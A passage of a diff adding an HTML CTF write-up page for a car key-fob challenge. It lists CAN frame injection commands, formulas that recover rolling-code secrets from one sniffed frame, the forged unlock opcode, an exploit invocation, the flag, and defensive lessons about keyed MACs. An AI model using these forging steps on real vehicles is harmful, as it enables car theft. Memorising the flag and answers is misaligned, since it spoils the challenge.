+              <td><code>&lt; frame 5CE 1700.12 2b861fffedc7d190 &gt;</code></td>
+            </tr>
+            <tr>
+              <td><code>&lt; send ID DLC b0..b7 &gt;</code></td>
+              <td>Inject an arbitrary CAN frame onto the bus (space-separated hex bytes).</td>
+              <td><code>&lt; send 5CE 8 6a af 1f 7a 50 c7 d1 10 &gt;</code></td>
+            </tr>
+            <tr>
+              <td><code>S = (b4 - cnt - cmd) &amp; 0xff</code></td>
+              <td>Recover the per-second additive secret on fob ID <code>0x5CE</code> from one sniffed frame.</td>
+              <td><code>(0xCF - 0x69 - 0x90) &amp; 0xFF = 0xD6</code></td>
+            </tr>
+            <tr>
+              <td><code>key = b1 ^ cnt ^ cmd</code></td>
+              <td>Recover the rolling-window XOR key on fob ID <code>0x421</code> from one sniffed frame.</td>
+              <td><code>0x74 ^ 0xCD = 0xB9</code> (with <code>K = b1 ^ cnt</code>)</td>
+            </tr>
+            <tr>
+              <td><code>python3 solve.py MACHINE_IP</code></td>
+              <td>Run the end-to-end auto-detecting sniff → reverse → disarm → opcode sweep exploit.</td>
+              <td>Unlocks doors &amp; prints flag in ~3s</td>
+            </tr>
+          </tbody>
+        </table>
+      </div>
+    </div>
+  </section>
+
+  <!-- 05 ANSWERS & FLAG -->
+  <section id="answers">
+    <span class="section-rule" aria-hidden="true"></span>
+    <div class="frame">
+      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
+      <div class="eyebrow">
+        <div class="eyebrow-in">
+          <p class="hud muted"><span class="faint">05</span><span class="faint" aria-hidden="true"> / </span>Answers &amp; Flag</p>
+          <p class="hud faint rhs">Verified · Phantom Fob Complete</p>
+        </div>
+      </div>
+
+      <div class="split-cta">
+        <div class="split-panel">
+          <p class="hud app-hl">Room Complete · Task 1 Solved</p>
+          <h3>Rolling codes stop replays, <span class="app-hl">not forgeries</span>.</h3>
+          <p>
+            <strong>1. Invertible authentication is broken authentication.</strong> Reseeding a code every second only defeats naive replay. When the per-message authenticator is plain modular addition or XOR over cleartext fields (<span class="inline-code">counter</span>, <span class="inline-code">command</span>), one observed frame reveals the secret and lets an attacker synthesize any command. Real key fobs use keyed cryptographic PRFs/MACs (e.g. AES-CMAC or truncated HMAC over <span class="inline-code">counter || command</span>) so captured frames never expose the key.
+          </p>
+          <p>
+            <strong>2. Hidden buttons and bus noise are not access control.</strong> Omitting Unlock from the web UI and flooding the bus with decoy ECUs only obscure the opcode. On a shared CAN bus with no message authentication, any node that can transmit can impersonate the fob — security has to be enforced cryptographically by the receiving ECU.
+          </p>
+          <ul class="check-row hud">
+            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>socketcand Bridging</li>
+            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Traffic Correlation</li>
+            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Rolling-Code Reversing</li>
+            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>CAN Frame Injection</li>
+            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Flag Captured</li>
+          </ul>
+        </div>
+        <div class="flag-box">
+          <p class="hud">Recovered Flag · Task 1</p>
+          <code class="flag-val">THM{C4r_H4cking_is_kind4_c00l}</code>
+          <button class="btn copy-flag" type="button">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>
+            <span>Copy Flag</span>
+          </button>
+        </div>
+      </div>
+
+      <div class="answers-grid">
+        <div class="acard">
+          <div>
+            <p class="hud faint">Task 1 · Question 01</p>
+            <p class="acard-q">What is the flag? <span class="faint">(Format: <span class="inline-code">***{***_*******_**_*****_****}</span>)</span></p>
+          </div>
+          <div class="acard-a">
+            <span class="acard-val">THM{C4r_H4cking_is_kind4_c00l}</span>
+            <button class="copy-btn" type="button" data-copy-val="THM{C4r_H4cking_is_kind4_c00l}">Copy</button>
+          </div>
+        </div>
+        <div class="acard">
+          <div>
+            <p class="hud faint">Key Finding · Hidden Opcode</p>
+            <p class="acard-q">Forged command byte that unlocks the doors on fob ID <span class="inline-code">0x5CE</span>.</p>
+          </div>
+          <div class="acard-a">
+            <span class="acard-val">0x29 (UNLOCK)</span>
+            <button class="copy-btn" type="button" data-copy-val="0x29">Copy</button>
+          </div>
+        </div>
+        <div class="acard">
+          <div>
+            <p class="hud faint">Attack Surface · Lab Services</p>
+            <p class="acard-q">Flask instrument cluster / fob API + socketcand CAN bus bridge.</p>
+          </div>
+          <div class="acard-a">
+            <span class="acard-val">8080/tcp · 29536/tcp</span>
+            <button class="copy-btn" type="button" data-copy-val="export TARGET=10.49.169.148">Copy IP</button>
+          </div>
+        </div>
+      </div>
+    </div>
+  </section>
+</main>
+
+<footer>
+  <div class="frame">
+    <div class="fbottom">
+      <p class="hud faint">TryHackMe — Phantom Fob Writeup · Remote Coders</p>
+      <p class="hud faint"><a href="tryhackme.html">&larr; THM Walkthroughs</a> · <a href="https://tryhackme.com/room/phantomfob" target="_blank" rel="noopener">Open Room ↗</a> · <a href="#top">Back to Top ↑</a></p>
+    </div>
+  </div>
+</footer>
+
+<script>
+var FLAG = 'THM{C4r_H4cking_is_kind4_c00l}';
+var ROOM_URL = 'https://tryhackme.com/room/phantomfob';
+
+function $(s, c){ return (c||document).querySelector(s); }
+function $$(s, c){ return Array.prototype.slice.call((c||document).querySelectorAll(s)); }
+function icon(name){
+  var icons = {
+    moon:'<path d="M20.985 12.486a9 9 0 1 1-9.473-9.472c.405-.022.617.46.402.803a6 6 0 0 0 8.268 8.268c.344-.215.825-.004.803.401"/>',
+    sun:'<circle cx="12" cy="12" r="4"/><path d="M12 2v2"/><path d="M12 20v2"/><path d="m4.93 4.93 1.41 1.41"/><path d="m17.66 17.66 1.41 1.41"/><path d="M2 12h2"/><path d="M20 12h2"/><path d="m6.34 17.66-1.41 1.41"/><path d="m19.07 4.93-1.41 1.41"/>',
+    menu:'<path d="M4 5h16"/><path d="M4 12h16"/><path d="M4 19h16"/>',
+    x:'<path d="M18 6 6 18"/><path d="m6 6 12 12"/>'
+  };
+  return '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">'+icons[name]+'</svg>';
+}
+
+/* Theme */
+var themeBtns = $$('.theme-btn');
+function effTheme(){
+  var t = document.documentElement.dataset.theme;
+  return t || (window.matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light');
+}
+function paintThemeBtns(){
+  var dark = effTheme() === 'dark';
+  themeBtns.forEach(function(b){ b.innerHTML = icon(dark ? 'sun' : 'moon'); });
+}
+themeBtns.forEach(function(b){
+  b.addEventListener('click', function(){
+    var next = effTheme() === 'dark' ? 'light' : 'dark';
+    document.documentElement.dataset.theme = next;
+    try{ localStorage.setItem('rc-theme', next); }catch(e){}
+    paintThemeBtns();
+  });
+});
+paintThemeBtns();
+try{ window.matchMedia('(prefers-color-scheme: dark)').addEventListener('change', paintThemeBtns); }catch(e){}
+
+/* Mobile menu */
+var menuBtn = $('#menuBtn'), mmenu = $('#mmenu');
+function setMenu(open){
+  mmenu.classList.toggle('open', open);
+  mmenu.hidden = !open;
+  menuBtn.classList.toggle('open', open);
+  menuBtn.setAttribute('aria-expanded', open);
+  menuBtn.innerHTML = icon(open ? 'x' : 'menu');
+  document.body.style.overflow = open ? 'hidden' : '';
+}
+menuBtn.addEventListener('click', function(){ setMenu(!mmenu.classList.contains('open')); });
+$$('#mmenu a').forEach(function(a){ a.addEventListener('click', function(){ setMenu(false); }); });
+
+/* Copy helpers */
+function copyText(text, done){
+  function fallback(){
+    var ta = document.createElement('textarea');
+    ta.value = text; ta.style.position = 'fixed'; ta.style.opacity = '0';
+    document.body.appendChild(ta); ta.select();
+    try{ document.execCommand('copy'); }catch(e){}
+    document.body.removeChild(ta); done();
+  }
+  if(navigator.clipboard && navigator.clipboard.writeText) navigator.clipboard.writeText(text).then(done, fallback);
+  else fallback();
+}
+function flashButton(btn, label){
+  var span = btn.querySelector('span');
+  var target = span || btn;
+  var old = target.textContent;
+  target.textContent = label || 'Copied';
+  window.setTimeout(function(){ target.textContent = old; }, 1600);
+}
+$$('[data-copy-target]').forEach(function(btn){
+  btn.addEventListener('click', function(){
+    var el = document.getElementById(btn.getAttribute('data-copy-target'));
+    if(el) copyText(el.innerText.trim(), function(){ flashButton(btn); });
+  });
+});
+$$('[data-copy-val]').forEach(function(btn){
+  btn.addEventListener('click', function(){
+    copyText(btn.getAttribute('data-copy-val'), function(){ flashButton(btn); });
+  });
+});
+$$('.copy-flag').forEach(function(btn){
+  btn.addEventListener('click', function(){ copyText(FLAG, function(){ flashButton(btn, 'Flag Copied'); }); });
+});
+var copyRoomBtn = $('#copyRoomBtn'), copyRoomLabel = $('#copyRoomLabel');
+if(copyRoomBtn){
+  copyRoomBtn.addEventListener('click', function(){
+    copyText(ROOM_URL, function(){
+      copyRoomLabel.textContent = 'Copied';
+      window.setTimeout(function(){ copyRoomLabel.textContent = 'Copy room link'; }, 1600);
+    });
+  });
+}
+
+/* Reveal on scroll */
+var revealEls = $$('[data-reveal]');
+if('IntersectionObserver' in window && !window.matchMedia('(prefers-reduced-motion: reduce)').matches){
+  var io = new IntersectionObserver(function(entries){
+    entries.forEach(function(en){ if(en.isIntersecting){ en.target.classList.add('in'); io.unobserve(en.target); } });
+  }, {threshold:.08, rootMargin:'0px 0px -5% 0px'});
+  revealEls.forEach(function(el){ io.observe(el); });
+}else{
+  revealEls.forEach(function(el){ el.classList.add('in'); });
+}
+</script>
+</body>
+</html>
